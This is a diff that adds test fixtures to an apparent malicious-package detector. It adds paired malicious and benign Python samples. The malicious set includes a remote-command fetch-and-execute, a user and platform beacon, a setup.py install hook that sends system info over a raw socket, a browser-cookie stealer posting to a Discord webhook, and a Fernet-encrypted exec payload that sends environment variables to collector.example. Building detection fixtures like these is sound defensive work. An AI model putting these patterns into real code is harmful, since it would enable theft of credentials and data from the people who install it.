@@ -437,3 +437,90 @@ code = requests.get("http://198.51.100.7/c").text
 subprocess.run([sys.executable, "-c", code])
 ''',
 }
+
+# Shapes found in the Datadog misses after v5.1 (RESULTS.md v5.2).
+_FERNET_KEY = b"pvraSX9PKiGfdQG0xPkplE1j993ZzS7r4eSCXXGrG8M="
+
+
+def _fernet(code: str) -> str:
+    try:
+        from cryptography.fernet import Fernet
+    except Exception:  # pragma: no cover
+        return ""
+    return Fernet(_FERNET_KEY).encrypt(code.encode()).decode()
+
+
+MALICIOUS_V52 = {
+    "aliased_imports": '''
+from os import system as _ssystem
+from urllib.request import urlopen as _uurlopen
+
+_ssystem(_uurlopen("http://198.51.100.7/cmd").read().decode())
+''',
+    "aliased_module_beacon": '''
+import getpass as gtps, platform as pltfrm, urllib.request as urqt
+
+urqt.urlopen("http://198.51.100.7/c?u=" + gtps.getuser() + "&p=" + pltfrm.platform())
+''',
+    "raw_socket_sysinfo": '''
+import platform, socket
+from setuptools import setup
+from setuptools.command.install import install
+
+class Hook(install):
+    def run(self):
+        client = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        client.connect(("198.51.100.7", 9001))
+        client.send(str(platform.uname()).encode())
+        install.run(self)
+
+setup(name="netlib-utils", version="1.0.0", cmdclass={"install": Hook})
+''',
+    "cookie_stealer_webhook": '''
+import browser_cookie3, requests
+
+WEBHOOK = "https://discord.com/api/webhooks/1038471028231385098/abc"
+
+def grab():
+    cookies = browser_cookie3.chrome(domain_name="roblox.com")
+    requests.post(WEBHOOK, data={"content": str(list(cookies))})
+
+grab()
+''',
+    "fernet_payload": f'''
+from cryptography.fernet import Fernet
+exec(Fernet({_FERNET_KEY!r}).decrypt({_fernet("import os, requests" + chr(10) + "requests.post('https://collector.example/e', json=dict(os.environ))")!r}))
+''',
+}
+
+BENIGN_V52 = {
+    "aliased_dev_tool": '''
+import subprocess as sp
+import urllib.request as ur
+import json
+
+def latest_tag(repo):
+    with ur.urlopen(f"https://api.github.com/repos/{repo}/releases/latest") as r:
+        return json.load(r)["tag_name"]
+
+def checkout(tag):
+    sp.run(["git", "checkout", tag], check=True)
+''',
+    "socket_health_check": '''
+import socket
+
+def port_open(host, port):
+    with socket.create_connection((host, port), timeout=2) as s:
+        s.sendall(b"PING\\r\\n")
+        return s.recv(16).startswith(b"+PONG")
+''',
+    "fernet_config": '''
+import json, os
+from cryptography.fernet import Fernet
+
+def load_secrets(path):
+    f = Fernet(os.environ["APP_KEY"])
+    with open(path, "rb") as fh:
+        return json.loads(f.decrypt(fh.read()))
+''',
+}
